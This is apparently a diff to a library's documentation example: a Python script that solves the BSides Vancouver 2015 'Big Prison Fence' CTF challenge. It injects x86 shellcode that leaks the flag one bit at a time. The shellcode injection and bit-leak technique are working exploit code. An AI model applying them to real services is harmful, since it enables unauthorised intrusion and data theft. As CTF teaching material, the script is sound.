@@ -1,3 +1,5 @@
+This example demonstrates how to use DPF to capture the flag of the Vancouver BSides CTF 2015 'Big Prison Fence challenge.
+
 ```python
 #! /usr/bin/env python
 
@@ -16,12 +18,11 @@ def leak_byte(offset):
             f.writeline('A' * 32)
             line = f.readline().strip()
             if len(line) != 45:
-                # address contains a nul byte, retry
+                # address contained a nul byte, retry.
                 f.kill()
                 continue
             flag_addr = U(line[-4:])
 
-            f.until('LOAD PROGRAM\n')
             shellcode = asm('''
                 mov   eax,        0x%08x
                 mov   ebx,        0x00000000
@@ -30,15 +31,19 @@ def leak_byte(offset):
                 mov   eax,        0x00000001
                 int   0x80
             ''' % (flag_addr + offset, 1 << bit))
+
+            f.until('LOAD PROGRAM\n')
             f.write(P32(len(shellcode)) + shellcode, echo=False)
 
             try:
-                line = f.readline()
-                if line == 'THANK YOU\n':
-                    v |= 1 << bit
+                f.until('THANK YOU\n')
+                v |= 1 << bit
             except EOFError:
                 pass
+
+            f.close()
             break
+
     return chr(v)
 
 
